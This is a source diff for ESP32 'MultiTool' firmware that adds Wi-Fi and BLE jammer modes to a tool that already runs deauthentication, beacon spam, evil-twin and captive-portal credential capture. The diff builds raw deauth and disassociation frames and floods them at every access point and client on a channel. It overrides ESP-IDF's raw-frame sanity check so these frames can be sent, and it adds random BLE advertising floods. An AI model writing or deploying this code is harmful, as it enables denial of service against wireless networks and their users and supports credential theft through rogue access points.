@@ -5,6 +5,7 @@
 #include <WiFi.h>
 #include <WebServer.h>
 #include <DNSServer.h>
+#include <Preferences.h>
 #include <Update.h>
 #include <NimBLEDevice.h>
 #include <NimBLEAdvertising.h>
@@ -20,12 +21,14 @@
 // ---------------------------------------------------------------------------
 // Configuration
 // ---------------------------------------------------------------------------
-#define FW_VERSION_STR   "1.1.0"
+#define FW_VERSION_STR   "1.2.0"
 #define AP_SSID_DEFAULT  "C3-MultiTool"
 #define AP_PASS_DEFAULT  "multitool123"
+#define AP_PREFS_NS      "multitool"
 #define AP_CHANNEL_DEF   1
 #define ADMIN_USER       "admin"
 #define ADMIN_PASS       "c3admin"
+#define ADMIN_REALM      "MultiTool Admin"
 
 #define MAX_SCAN         40
 #define MAX_CREDS        20
@@ -43,6 +46,16 @@ static const uint8_t BCAST_MAC[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
 static WebServer server(80);
 static DNSServer dnsServer;
 
+// ESP-IDF 5.5 validates raw 802.11 frames in esp_wifi_80211_tx() through a
+// precompiled symbol. The build weakens it in libnet80211.a so this strong
+// definition takes over and permits the deauth/beacon/jammer management frames.
+extern "C" int ieee80211_raw_frame_sanity_check(int32_t arg, int32_t arg2, int32_t arg3) {
+  (void)arg;
+  (void)arg2;
+  (void)arg3;
+  return 0;
+}
+
 // ---------------------------------------------------------------------------
 // State
 // ---------------------------------------------------------------------------
@@ -54,12 +67,20 @@ enum Mode : uint8_t {
   MODE_PORTAL,
   MODE_EVIL,
   MODE_BLE,
-  MODE_REPEATER
+  MODE_REPEATER,
+  MODE_JAMMER_WIFI,
+  MODE_JAMMER_BLE
 };
 
 static Mode currentMode = MODE_IDLE_AP;
 static uint32_t attackEndsAt = 0;
 static uint32_t rebootAt = 0;
+
+// Persistent control AP settings (NVS namespace AP_PREFS_NS)
+static String controlApSsid = AP_SSID_DEFAULT;
+static String controlApPass = AP_PASS_DEFAULT;
+static bool currentApSecured = true;
+static uint32_t apRefreshAt = 0;
 
 struct ApInfo {
   String ssid;
@@ -76,7 +97,11 @@ static bool scanInProgress = false;
 enum PendingType : uint8_t {
   ACT_NONE = 0, ACT_SCAN, ACT_DEAUTH, ACT_DEAUTH_ALL, ACT_BEACON,
   ACT_BLE, ACT_PORTAL, ACT_EVIL, ACT_STOP, ACT_WIFI, ACT_UNLINK, ACT_REBOOT,
-  ACT_REPEATER
+  ACT_REPEATER, ACT_JAMMER
+};
+enum JammerKind : uint8_t {
+  JAMMER_KIND_WIFI = 1,
+  JAMMER_KIND_BLE = 2
 };
 struct PendingAction {
   PendingType type = ACT_NONE;
@@ -129,16 +154,26 @@ static volatile uint16_t seenClientHead = 0;
 static volatile uint16_t seenClientCount = 0;
 static portMUX_TYPE sniffMux = portMUX_INITIALIZER_UNLOCKED;
 
-// BLE spam
+// BLE spam / BLE jammer share a persistent NimBLE session per active run.
 static bool bleActive = false;
+static bool bleJammerActive = false;
 static bool bleStackInited = false;
+static bool bleAdvActive = false;
 static uint8_t blePresetMode = 0;
 static uint32_t bleBursts = 0;
 static uint32_t bleNextBurstAt = 0;
+static uint32_t bleBurstEndsAt = 0;
 static uint32_t bleCycle = 0;
 static String bleError;
 static NimBLEAdvertising *bleAdv = nullptr;
 static NimBLEServer *bleServer = nullptr;
+
+// Wi-Fi / BLE jammer
+static uint8_t jammerChannel = 1;
+static uint32_t jammerFrames = 0;
+static uint32_t jammerBursts = 0;
+static uint32_t lastJammerAt = 0;
+static String jammerError;
 
 // STA link
 static bool staConnecting = false;
@@ -151,7 +186,6 @@ static String repeaterUpSsid;
 static String repeaterApSsid;
 static String repeaterError;
 static IPAddress repeaterDhcpDns(0, 0, 0, 0);
-static bool repeaterDnsSynced = false;
 static uint32_t repeaterNextNaptTry = 0;
 
 // OTA upload state
@@ -194,6 +228,8 @@ static const char *modeToStr(Mode m) {
     case MODE_EVIL:       return "EVIL_TWIN";
     case MODE_BLE:        return "BLE_SPAM";
     case MODE_REPEATER:   return "REPEATER";
+    case MODE_JAMMER_WIFI:return "JAMMER_WIFI";
+    case MODE_JAMMER_BLE: return "JAMMER_BLE";
   }
   return "UNKNOWN";
 }
@@ -322,6 +358,94 @@ static void makeRandomBssid(uint8_t bssid[6]) {
 }
 
 // ---------------------------------------------------------------------------
+// Persistent control AP settings
+// ---------------------------------------------------------------------------
+static bool validApSsid(const String &s) {
+  return s.length() >= 1 && s.length() <= 32;
+}
+
+static bool validApPass(const String &s) {
+  return s.length() == 0 || (s.length() >= 8 && s.length() <= 63);
+}
+
+static void loadApSettings() {
+  controlApSsid = AP_SSID_DEFAULT;
+  controlApPass = AP_PASS_DEFAULT;
+  Preferences prefs;
+  if (prefs.begin(AP_PREFS_NS, true)) {
+    if (prefs.isKey("ap_ssid")) {
+      String ssid = prefs.getString("ap_ssid", "");
+      if (validApSsid(ssid)) controlApSsid = ssid;
+    }
+    if (prefs.getBool("ap_open", false)) {
+      controlApPass = "";
+    } else if (prefs.isKey("ap_pass")) {
+      String pass = prefs.getString("ap_pass", "");
+      if (pass.length() >= 8 && pass.length() <= 63) controlApPass = pass;
+    }
+    prefs.end();
+  }
+  currentApSecured = controlApPass.length() > 0;
+  Serial.printf("[ap] control settings: ssid='%s' (%s)\n",
+                controlApSsid.c_str(), currentApSecured ? "WPA2" : "OPEN");
+}
+
+static bool saveApSettings(const String &ssid, const String &pass) {
+  Preferences prefs;
+  if (!prefs.begin(AP_PREFS_NS, false)) {
+    Serial.println(F("[ap] failed to open preferences"));
+    return false;
+  }
+  bool open = pass.length() == 0;
+  size_t ssidWritten = prefs.putString("ap_ssid", ssid);
+  size_t openWritten = prefs.putBool("ap_open", open);
+  size_t passWritten = 0;
+  if (!open) passWritten = prefs.putString("ap_pass", pass);
+  prefs.end();
+  bool ok = (ssidWritten == ssid.length()) &&
+            (openWritten == 1) &&
+            (open || passWritten == pass.length());
+  Serial.printf("[ap] save settings %s\n", ok ? "ok" : "failed");
+  return ok;
+}
+
+// Bring the control softAP up with the persisted SSID/password. APClass::create()
+// only rewrites the Wi-Fi AP config when credentials/channel actually change, so
+// this also works for credential refresh while the AP is already running.
+static bool configureControlAp(uint8_t ch) {
+  if (ch < 1 || ch > 13) ch = 1;
+  bool secured = controlApPass.length() >= 8;
+  const char *passPtr = secured ? controlApPass.c_str() : nullptr;
+  wifi_auth_mode_t auth = secured ? WIFI_AUTH_WPA2_PSK : WIFI_AUTH_OPEN;
+  bool ok = WiFi.softAP(controlApSsid.c_str(), passPtr, ch, 0, 4, false, auth);
+  if (ok) currentApSecured = secured;
+  return ok;
+}
+
+static uint8_t controlApConfigChannel() {
+  wifi_config_t conf;
+  if (esp_wifi_get_config(WIFI_IF_AP, &conf) == ESP_OK &&
+      conf.ap.channel >= 1 && conf.ap.channel <= 13) {
+    return conf.ap.channel;
+  }
+  int ch = WiFi.channel();
+  return (ch >= 1 && ch <= 13) ? (uint8_t)ch : (uint8_t)AP_CHANNEL_DEF;
+}
+
+static void refreshControlAp() {
+  if (isPortalMode() || currentMode == MODE_REPEATER) return;
+  // Keep the AP's configured channel field so APClass::create() only changes
+  // credentials (in AP+STA mode the actual channel follows the STA anyway).
+  uint8_t ch = controlApConfigChannel();
+  if (configureControlAp(ch)) {
+    Serial.printf("[ap] control AP refreshed: ssid='%s' (%s) ch=%d\n",
+                  controlApSsid.c_str(), currentApSecured ? "WPA2" : "OPEN", (int)ch);
+  } else {
+    Serial.println(F("[ap] control AP refresh failed"));
+  }
+}
+
+// ---------------------------------------------------------------------------
 // Sniffer callback + collectors
 // ---------------------------------------------------------------------------
 static void snifferCb(void *buf, wifi_promiscuous_pkt_type_t type) {
@@ -409,19 +533,25 @@ static void stopBleSpam() {
     bleAdv = nullptr;
   }
   if (bleStackInited) {
-    NimBLEDevice::deinit();
+    // clearAll=true deletes the server/advertising objects so repeated runs do
+    // not leak or reuse stale NimBLE objects.
+    NimBLEDevice::deinit(true);
     bleStackInited = false;
   }
   bleAdv = nullptr;
   bleServer = nullptr;
-  bool wasBle = bleActive || currentMode == MODE_BLE;
-  bleActive = false;
+  bleAdvActive = false;
   bleNextBurstAt = 0;
-  if (currentMode == MODE_BLE) {
+  bleBurstEndsAt = 0;
+  bool wasBle = bleActive || bleJammerActive ||
+                currentMode == MODE_BLE || currentMode == MODE_JAMMER_BLE;
+  bleActive = false;
+  bleJammerActive = false;
+  if (currentMode == MODE_BLE || currentMode == MODE_JAMMER_BLE) {
     currentMode = MODE_IDLE_AP;
     attackEndsAt = 0;
   }
-  if (wasBle) Serial.println(F("[ble] spam stopped"));
+  if (wasBle) Serial.println(F("[ble] radio stopped"));
 }
 
 // Normal TX power. Max power (20 dBm) can brown out small boards like the
@@ -476,10 +606,10 @@ static bool startControlAP(uint8_t channel) {
   if (!WiFi.softAPConfig(AP_IP, AP_IP, AP_MASK)) {
     Serial.println(F("[ap] softAPConfig failed"));
   }
-  bool ok = WiFi.softAP(AP_SSID_DEFAULT, AP_PASS_DEFAULT, channel, 0, 4, false,
-                        WIFI_AUTH_WPA2_PSK);
-  Serial.printf("[ap] softAP: %s ssid='%s' ip=%s ch=%u\n",
+  bool ok = configureControlAp(channel);
+  Serial.printf("[ap] softAP: %s ssid='%s' (%s) ip=%s ch=%u\n",
                 ok ? "ok" : "FAILED", WiFi.softAPSSID().c_str(),
+                currentApSecured ? "WPA2" : "OPEN",
                 WiFi.softAPIP().toString().c_str(), (unsigned)channel);
   applyMaxTxPower();
   return ok;
@@ -491,18 +621,19 @@ static bool startControlAP(uint8_t channel) {
 // interferes with other modes, with a cooldown between restarts.
 static void checkControlAP() {
   if (currentMode != MODE_IDLE_AP) return;
+  if (apRefreshAt != 0) return;  // credential refresh in progress
   static uint32_t lastCheck = 0;
   static uint32_t lastRestart = 0;
   uint32_t now = millis();
   if (now - lastCheck < 3000) return;
   lastCheck = now;
   bool modeOk = (WiFi.getMode() & WIFI_MODE_AP) != 0;
-  bool ssidOk = WiFi.softAPSSID() == AP_SSID_DEFAULT;
+  bool ssidOk = WiFi.softAPSSID() == controlApSsid;
   bool ipOk = WiFi.softAPIP() != IPAddress(0, 0, 0, 0);
   if (modeOk && ssidOk && ipOk) return;
-  Serial.printf("[ap] health check FAILED mode=%d ssid='%s' ip=%s\n",
+  Serial.printf("[ap] health check FAILED mode=%d ssid='%s' ip=%s expected='%s'\n",
                 (int)WiFi.getMode(), WiFi.softAPSSID().c_str(),
-                WiFi.softAPIP().toString().c_str());
+                WiFi.softAPIP().toString().c_str(), controlApSsid.c_str());
   if (now - lastRestart < 10000) return;
   lastRestart = now;
   Serial.println(F("[ap] restarting control AP"));
@@ -531,7 +662,11 @@ static void startIdleAP() {
   startControlAP(AP_CHANNEL_DEF);
   if (hadRepeaterDns) setApDhcpDns(false, IPAddress(0, 0, 0, 0));
   repeaterDhcpDns = IPAddress(0, 0, 0, 0);
-  repeaterDnsSynced = false;
+  jammerChannel = 1;
+  jammerFrames = 0;
+  jammerBursts = 0;
+  lastJammerAt = 0;
+  jammerError = "";
   applyMaxTxPower();
   currentMode = MODE_IDLE_AP;
   attackEndsAt = 0;
@@ -546,7 +681,7 @@ static void enterAttackBase(uint8_t ch) {
   WiFi.mode(WIFI_AP);
   // Keep the control AP's SSID/password on the target channel so the web UI
   // can be reached again while a single-channel attack is running.
-  WiFi.softAP(AP_SSID_DEFAULT, AP_PASS_DEFAULT, ch, 0, 4, false, WIFI_AUTH_WPA2_PSK);
+  configureControlAp(ch);
   esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
   WiFi.softAPConfig(AP_IP, AP_IP, AP_MASK);
   applyMaxTxPower();
@@ -566,8 +701,24 @@ static bool txDeauth(const uint8_t dest[6], const uint8_t src[6], const uint8_t 
   uint8_t frame[26];
   frame[0] = 0xC0; // deauth
   frame[1] = 0x00;
-  frame[2] = 0x3A;
-  frame[3] = 0x01;
+  frame[2] = 0x00;
+  frame[3] = 0x00;
+  memcpy(frame + 4, dest, 6);
+  memcpy(frame + 10, src, 6);
+  memcpy(frame + 16, bssid, 6);
+  frame[22] = 0xF0;
+  frame[23] = 0xFF;
+  frame[24] = reason;
+  frame[25] = 0x00;
+  return esp_wifi_80211_tx(WIFI_IF_AP, frame, sizeof(frame), false) == ESP_OK;
+}
+
+static bool txDisassoc(const uint8_t dest[6], const uint8_t src[6], const uint8_t bssid[6], uint8_t reason) {
+  uint8_t frame[26];
+  frame[0] = 0xA0; // disassociation
+  frame[1] = 0x00;
+  frame[2] = 0x00;
+  frame[3] = 0x00;
   memcpy(frame + 4, dest, 6);
   memcpy(frame + 10, src, 6);
   memcpy(frame + 16, bssid, 6);
@@ -664,86 +815,193 @@ static void buildBleAdvData(uint8_t type, NimBLEAdvertisementData &adv) {
   }
 }
 
-static bool bleBurst(uint8_t type) {
+static void buildBleJammerData(NimBLEAdvertisementData &adv) {
+  // 31-byte legacy advertising payload (maximum): random manufacturer data.
+  uint8_t buf[31];
+  buf[0] = 30;
+  buf[1] = 0xFF;
+  esp_fill_random(buf + 2, sizeof(buf) - 2);
+  adv.addData(buf, sizeof(buf));
+}
+
+static void makeBleRandomAddress(uint8_t out[6]) {
+  for (;;) {
+    esp_fill_random(out, 6);
+    // Top two bits 11 mark a static random address; the remaining 46-bit
+    // random part must not be all zeros or all ones (NimBLE rejects popcount
+    // 0 or 46).
+    out[5] = (uint8_t)((out[5] & 0x3F) | 0xC0);
+    int ones = 0;
+    for (int i = 0; i < 5; i++) ones += __builtin_popcount(out[i]);
+    ones += __builtin_popcount(out[5] & 0x3F);
+    if (ones != 0 && ones != 46) return;
+  }
+}
+
+// Keep one NimBLE session alive for the whole spam/jammer run. Re-initialising
+// the controller and creating objects on every burst caused the old code to
+// miss bursts, block for 150 ms, and leak/stale server objects.
+static bool ensureBleSession() {
+  if (bleStackInited) return true;
   if (!NimBLEDevice::init("")) {
     bleError = "NimBLE init failed";
     return false;
   }
   bleStackInited = true;
   NimBLEDevice::setPower(20);
-
-  // Rotate the advertising address on every burst. esp_base_mac_addr_set() is
-  // ignored once the radio is running, so drive the address through NimBLE.
-  // Top two bits 11 mark a static random address.
-  uint8_t advAddr[6];
-  esp_fill_random(advAddr, 6);
-  advAddr[5] = (advAddr[5] & 0x3F) | 0xC0;
-  NimBLEDevice::setOwnAddr(advAddr);
-  NimBLEDevice::setOwnAddrType(BLE_OWN_ADDR_RANDOM);
-
   bleServer = NimBLEDevice::createServer();
   if (!bleServer) {
-    NimBLEDevice::deinit();
-    bleStackInited = false;
     bleError = "BLE server failed";
+    NimBLEDevice::deinit(true);
+    bleStackInited = false;
+    bleAdv = nullptr;
+    bleServer = nullptr;
     return false;
   }
   bleAdv = bleServer->getAdvertising();
   if (!bleAdv) {
-    NimBLEDevice::deinit();
-    bleStackInited = false;
-    bleServer = nullptr;
     bleError = "BLE advertising failed";
+    NimBLEDevice::deinit(true);
+    bleStackInited = false;
+    bleAdv = nullptr;
+    bleServer = nullptr;
     return false;
   }
+  // Non-connectable, non-scannable advertising (ADV_NONCONN_IND).
+  bleAdv->setConnectableMode(BLE_GAP_CONN_MODE_NON);
+  bleAdv->setDiscoverableMode(BLE_GAP_DISC_MODE_NON);
+  bleAdv->enableScanResponse(false);
+  return true;
+}
 
+static bool bleStartAdv(bool jammer, uint8_t type) {
+  if (!ensureBleSession()) return false;
+  if (!bleAdv) {
+    bleError = "BLE advertising unavailable";
+    return false;
+  }
+  if (bleAdvActive) {
+    bleAdv->stop();
+    bleAdvActive = false;
+  }
+  uint8_t advAddr[6];
+  makeBleRandomAddress(advAddr);
+  if (!NimBLEDevice::setOwnAddr(advAddr)) {
+    bleError = "BLE address failed";
+    return false;
+  }
+  if (!NimBLEDevice::setOwnAddrType(BLE_OWN_ADDR_RANDOM)) {
+    bleError = "BLE address type failed";
+    return false;
+  }
   NimBLEAdvertisementData adv;
-  buildBleAdvData(type, adv);
-  bleAdv->setAdvertisementData(adv);
+  if (jammer) buildBleJammerData(adv);
+  else buildBleAdvData(type, adv);
+  if (!bleAdv->setAdvertisementData(adv)) {
+    bleError = "BLE adv data failed";
+    return false;
+  }
   bleAdv->setMinInterval(0x20);
   bleAdv->setMaxInterval(0x20);
-
-  bool started = bleAdv->start();
-  if (started) delay(150);
-  bleAdv->stop();
-  NimBLEDevice::deinit();
-  bleStackInited = false;
-  bleAdv = nullptr;
-  bleServer = nullptr;
-  return started;
+  if (!bleAdv->start()) {
+    bleError = "BLE start failed";
+    return false;
+  }
+  bleAdvActive = true;
+  return true;
 }
 
 static void loopBleSpam() {
   if (!bleActive) return;
   uint32_t now = millis();
+  if (bleAdvActive) {
+    if ((int32_t)(now - bleBurstEndsAt) >= 0) {
+      if (bleAdv) bleAdv->stop();
+      bleAdvActive = false;
+      bleNextBurstAt = now + 20;
+    }
+    return;
+  }
   if ((int32_t)(now - bleNextBurstAt) < 0) return;
   uint8_t type = blePresetMode;
   if (type == 0) {
     type = (uint8_t)(1 + (bleCycle % 5));
     bleCycle++;
   }
-  bool ok = bleBurst(type);
-  if (ok) {
+  if (bleStartAdv(false, type)) {
     bleBursts++;
     bleError = "";
-  } else if (bleError.length() == 0) {
-    bleError = "advertise failed";
+    bleBurstEndsAt = now + 130;
+  } else {
+    if (bleError.length() == 0) bleError = "advertise failed";
+    if (!bleStackInited) {
+      stopBleSpam();
+      return;
+    }
+    bleNextBurstAt = now + 250;
   }
-  bleNextBurstAt = millis() + 25;
 }
 
 static void startBleSpam(uint8_t preset, int duration) {
   if (currentMode != MODE_IDLE_AP || scanInProgress) return;
   stopBleSpam();
   bleActive = true;
+  bleJammerActive = false;
   blePresetMode = preset;
   bleBursts = 0;
   bleCycle = 0;
   bleError = "";
+  bleAdvActive = false;
   bleNextBurstAt = millis();
   currentMode = MODE_BLE;
   setAttackEnd(duration);
   Serial.printf("[ble] spam start preset=%s dur=%d\n", blePresetName(preset), duration);
+}
+
+static void loopBleJammer() {
+  if (!bleJammerActive) return;
+  uint32_t now = millis();
+  if (bleAdvActive) {
+    if ((int32_t)(now - bleBurstEndsAt) >= 0) {
+      if (bleAdv) bleAdv->stop();
+      bleAdvActive = false;
+      bleNextBurstAt = now + 8;
+    }
+    return;
+  }
+  if ((int32_t)(now - bleNextBurstAt) < 0) return;
+  if (bleStartAdv(true, 0)) {
+    jammerBursts++;
+    jammerError = "";
+    bleError = "";
+    bleBurstEndsAt = now + 180;
+  } else {
+    jammerError = bleError.length() ? bleError : String("BLE jammer failed");
+    if (!bleStackInited) {
+      stopBleSpam();
+      return;
+    }
+    bleNextBurstAt = now + 250;
+  }
+}
+
+static void startJammerBle(int duration) {
+  if (currentMode != MODE_IDLE_AP || scanInProgress) return;
+  stopBleSpam();
+  bleJammerActive = true;
+  bleActive = false;
+  bleError = "";
+  jammerError = "";
+  bleBursts = 0;
+  bleCycle = 0;
+  jammerBursts = 0;
+  jammerFrames = 0;
+  jammerChannel = 0;
+  bleAdvActive = false;
+  bleNextBurstAt = millis();
+  currentMode = MODE_JAMMER_BLE;
+  setAttackEnd(duration);
+  Serial.printf("[jammer] BLE advertising flood dur=%d\n", duration);
 }
 
 // ---------------------------------------------------------------------------
@@ -909,6 +1167,101 @@ static void runBeaconStep() {
 }
 
 // ---------------------------------------------------------------------------
+// Wi-Fi jammer: fixed-channel deauth/disassoc/beacon flood at normal TX power.
+// The control AP stays on the jammed channel so the UI can stop it or the
+// timer can restore the idle AP.
+// ---------------------------------------------------------------------------
+static void startJammerWifi(uint8_t ch, int duration) {
+  if (ch < 1 || ch > 13) ch = 1;
+  enterAttackBase(ch);
+  jammerChannel = ch;
+  jammerFrames = 0;
+  jammerBursts = 0;
+  jammerError = "";
+  lastJammerAt = 0;
+  currentMode = MODE_JAMMER_WIFI;
+  setAttackEnd(duration);
+  Serial.printf("[jammer] Wi-Fi flood ch=%u dur=%d\n", (unsigned)ch, duration);
+}
+
+static void runJammerWifiStep() {
+  uint32_t now = millis();
+  if (now - lastJammerAt < 6) return;
+  lastJammerAt = now;
+
+  uint8_t apList[16][6];
+  int apN = 0;
+  portENTER_CRITICAL(&sniffMux);
+  uint16_t apCount = seenApCount;
+  if (apCount > SEEN_AP_MAX) apCount = SEEN_AP_MAX;
+  uint16_t apHead = seenApHead % SEEN_AP_MAX;
+  for (uint16_t i = 0; i < apCount && apN < 16; i++) {
+    uint16_t pos = (uint16_t)((apHead + SEEN_AP_MAX - 1 - i) % SEEN_AP_MAX);
+    const SeenAp &a = seenAps[pos];
+    if (a.channel != jammerChannel) continue;
+    if (a.bssid[0] & 0x01) continue;
+    bool dup = false;
+    for (int j = 0; j < apN; j++) if (memcmp(apList[j], a.bssid, 6) == 0) { dup = true; break; }
+    if (!dup) memcpy(apList[apN++], a.bssid, 6);
+  }
+  portEXIT_CRITICAL(&sniffMux);
+  for (int i = 0; i < scanCount && apN < 16; i++) {
+    if (scanResults[i].channel != jammerChannel) continue;
+    if (scanResults[i].bssid[0] & 0x01) continue;
+    bool dup = false;
+    for (int j = 0; j < apN; j++) if (memcmp(apList[j], scanResults[i].bssid, 6) == 0) { dup = true; break; }
+    if (!dup) memcpy(apList[apN++], scanResults[i].bssid, 6);
+  }
+
+  uint8_t clList[24][6];
+  uint8_t clBssid[24][6];
+  int clN = 0;
+  portENTER_CRITICAL(&sniffMux);
+  uint16_t clCount = seenClientCount;
+  if (clCount > SEEN_CLIENT_MAX) clCount = SEEN_CLIENT_MAX;
+  uint16_t clHead = seenClientHead % SEEN_CLIENT_MAX;
+  for (uint16_t i = 0; i < clCount && clN < 24; i++) {
+    uint16_t pos = (uint16_t)((clHead + SEEN_CLIENT_MAX - 1 - i) % SEEN_CLIENT_MAX);
+    const SeenClient &c = seenClients[pos];
+    if (c.channel != jammerChannel) continue;
+    bool dup = false;
+    for (int j = 0; j < clN; j++) {
+      if (memcmp(clList[j], c.client, 6) == 0 && memcmp(clBssid[j], c.bssid, 6) == 0) {
+        dup = true;
+        break;
+      }
+    }
+    if (!dup) {
+      memcpy(clList[clN], c.client, 6);
+      memcpy(clBssid[clN], c.bssid, 6);
+      clN++;
+    }
+  }
+  portEXIT_CRITICAL(&sniffMux);
+
+  for (int i = 0; i < apN; i++) {
+    if (txDeauth(BCAST_MAC, apList[i], apList[i], 7)) jammerFrames++;
+    if (txDisassoc(BCAST_MAC, apList[i], apList[i], 8)) jammerFrames++;
+  }
+  for (int i = 0; i < clN; i++) {
+    if (txDeauth(clList[i], clBssid[i], clBssid[i], 7)) jammerFrames++;
+    if (txDeauth(clBssid[i], clList[i], clBssid[i], 7)) jammerFrames++;
+    if (txDisassoc(clList[i], clBssid[i], clBssid[i], 8)) jammerFrames++;
+    if (txDisassoc(clBssid[i], clList[i], clBssid[i], 8)) jammerFrames++;
+  }
+
+  uint8_t frame[128];
+  for (int k = 0; k < 3; k++) {
+    uint8_t bssid[6];
+    makeRandomBssid(bssid);
+    uint8_t ssid[32];
+    size_t slen = makeRandomSsid(ssid);
+    size_t flen = buildBeaconFrame(frame, bssid, ssid, slen, jammerChannel);
+    if (esp_wifi_80211_tx(WIFI_IF_AP, frame, flen, false) == ESP_OK) jammerFrames++;
+  }
+}
+
+// ---------------------------------------------------------------------------
 // Portal / evil twin
 // ---------------------------------------------------------------------------
 static void addCred(const String &u, const String &p) {
@@ -942,6 +1295,7 @@ static void execPortal(const String &ssidIn, int ch, int duration) {
   WiFi.setSleep(false);
   WiFi.mode(WIFI_AP);
   WiFi.softAP(ssid.c_str(), nullptr, ch, 0, 8, false, WIFI_AUTH_OPEN);
+  currentApSecured = false;
   esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
   WiFi.softAPConfig(AP_IP, AP_IP, AP_MASK);
   applyMaxTxPower();
@@ -984,6 +1338,7 @@ static void execEvil(int idx, int duration, bool deauth, const String &manualSsi
   WiFi.setSleep(false);
   WiFi.mode(WIFI_AP);
   WiFi.softAP(ssid.c_str(), nullptr, ch, 0, 8, false, WIFI_AUTH_OPEN);
+  currentApSecured = false;
   esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
   WiFi.softAPConfig(AP_IP, AP_IP, AP_MASK);
   applyMaxTxPower();
@@ -1094,10 +1449,14 @@ static void execUnlink() {
 // upstream STA connection through NAT, with DHCP and DNS served locally.
 // ---------------------------------------------------------------------------
 static void enableRepeaterNapt() {
+  // WiFi.AP.enableNAPT() requires the AP netif started bit (set from the
+  // WIFI_EVENT_AP_START event). Retry later if the event has not arrived yet.
+  if (!WiFi.AP.started()) return;
+
   IPAddress dns = WiFi.dnsIP();
-  if (dns == IPAddress(0, 0, 0, 0)) dns = REPEATER_DEFAULT_DNS;
+  bool haveDns = (dns != IPAddress(0, 0, 0, 0));
   bool dnsOk = true;
-  if (dns != repeaterDhcpDns) {
+  if (haveDns && dns != repeaterDhcpDns) {
     if (setApDhcpDns(true, dns)) {
       repeaterDhcpDns = dns;
       Serial.printf("[repeater] DHCP DNS set to %s\n", repeaterDhcpDns.toString().c_str());
@@ -1107,26 +1466,27 @@ static void enableRepeaterNapt() {
                     repeaterDhcpDns.toString().c_str(), dns.toString().c_str());
     }
   }
-  repeaterDnsSynced = dnsOk;
+  if (!repeaterNapt) {
+    if (WiFi.AP.enableNAPT(true)) {
+      repeaterNapt = true;
+      Serial.printf("[repeater] upstream online, NAPT enabled, dhcp dns=%s\n",
+                    repeaterDhcpDns.toString().c_str());
+    } else {
+      repeaterError = "NAT enable failed";
+      Serial.println(F("[repeater] failed to enable NAPT"));
+      return;
+    }
+  }
   if (!dnsOk) {
     repeaterError = "DHCP DNS update failed";
-  } else if (repeaterNapt) {
-    repeaterError = "";
-    return;
-  }
-  if (repeaterNapt) return;
-  if (WiFi.AP.enableNAPT(true)) {
-    repeaterNapt = true;
-    if (dnsOk) repeaterError = "";
-    Serial.printf("[repeater] upstream online, NAPT enabled, dhcp dns=%s\n",
-                  repeaterDhcpDns.toString().c_str());
+  } else if (!haveDns) {
+    repeaterError = "Waiting for upstream DNS";
   } else {
-    repeaterError = "NAT enable failed";
-    Serial.println(F("[repeater] failed to enable NAPT"));
+    repeaterError = "";
   }
 }
 
-static void execRepeater(const String &upSsid, const String &upPass, const String &apSsidIn,
+static bool execRepeater(const String &upSsid, const String &upPass, const String &apSsidIn,
                          const String &apPassIn, const String &bssidIn) {
   stopBleSpam();
   dnsServer.stop();
@@ -1144,21 +1504,19 @@ static void execRepeater(const String &upSsid, const String &upPass, const Strin
   wifi_auth_mode_t auth = (apPass.length() >= 8) ? WIFI_AUTH_WPA2_PSK : WIFI_AUTH_OPEN;
   const char *apPassPtr = (auth == WIFI_AUTH_OPEN) ? nullptr : apPass.c_str();
 
-  // Pin the scanned BSSID of the upstream network when known. This also
-  // prevents the STA from associating with the local softAP when the local AP
-  // reuses the upstream SSID. The STA scans all channels (channel 0) so it
-  // still finds the network if the cached channel is stale; the local AP
-  // starts on the scanned channel when known.
+  // Pin the scanned BSSID of the upstream network. This prevents the STA from
+  // associating with the local softAP when the local AP reuses the upstream
+  // SSID/password. The STA scans all channels (channel 0) so it still finds the
+  // network if the cached channel is stale; the local AP starts on the scanned
+  // channel when known.
   uint8_t upBssid[6] = {0};
   bool hasBssid = parseMac(bssidIn, upBssid);
   uint8_t apCh = 1;
-  bool chKnown = false;
   if (hasBssid) {
     for (int i = 0; i < scanCount; i++) {
       if (memcmp(scanResults[i].bssid, upBssid, 6) == 0) {
         if (scanResults[i].channel >= 1 && scanResults[i].channel <= 13) {
           apCh = scanResults[i].channel;
-          chKnown = true;
         }
         break;
       }
@@ -1167,25 +1525,21 @@ static void execRepeater(const String &upSsid, const String &upPass, const Strin
     // No explicit BSSID: pin the strongest scanned AP with this SSID.
     int bestRssi = -1000;
     for (int i = 0; i < scanCount; i++) {
-      if (scanResults[i].ssid == upSsid && scanResults[i].rssi > bestRssi) {
+      if ((scanResults[i].bssid[0] & 0x01) == 0 &&
+          scanResults[i].ssid == upSsid && scanResults[i].rssi > bestRssi) {
         memcpy(upBssid, scanResults[i].bssid, 6);
         hasBssid = true;
         bestRssi = scanResults[i].rssi;
         if (scanResults[i].channel >= 1 && scanResults[i].channel <= 13) {
           apCh = scanResults[i].channel;
-          chKnown = true;
         }
       }
     }
   }
-  if (!chKnown) {
-    for (int i = 0; i < scanCount; i++) {
-      if (scanResults[i].ssid == upSsid &&
-          scanResults[i].channel >= 1 && scanResults[i].channel <= 13) {
-        apCh = scanResults[i].channel;
-        break;
-      }
-    }
+  if (!hasBssid) {
+    Serial.println(F("[repeater] upstream BSSID unknown, restoring idle AP"));
+    startIdleAP();
+    return false;
   }
 
   WiFi.setSleep(false);
@@ -1194,13 +1548,19 @@ static void execRepeater(const String &upSsid, const String &upPass, const Strin
     delay(20);
   }
   WiFi.mode(WIFI_AP);
-  bool apOk = WiFi.softAP(apSsid.c_str(), apPassPtr, apCh, 0, 8, false, auth);
-  if (apOk) esp_wifi_set_channel(apCh, WIFI_SECOND_CHAN_NONE);
-  if (apOk) apOk = WiFi.softAPConfig(AP_IP, AP_IP, AP_MASK, AP_DHCP_START, REPEATER_DEFAULT_DNS);
+  delay(50);
+  bool apOk = WiFi.softAPConfig(AP_IP, AP_IP, AP_MASK, AP_DHCP_START, REPEATER_DEFAULT_DNS);
+  if (apOk) {
+    apOk = WiFi.softAP(apSsid.c_str(), apPassPtr, apCh, 0, 8, false, auth);
+  }
+  if (apOk) {
+    currentApSecured = (auth != WIFI_AUTH_OPEN);
+    esp_wifi_set_channel(apCh, WIFI_SECOND_CHAN_NONE);
+  }
   if (!apOk) {
     Serial.println(F("[repeater] local AP start failed, restoring idle AP"));
     startIdleAP();
-    return;
+    return false;
   }
   WiFi.mode(WIFI_AP_STA);
   applyMaxTxPower();
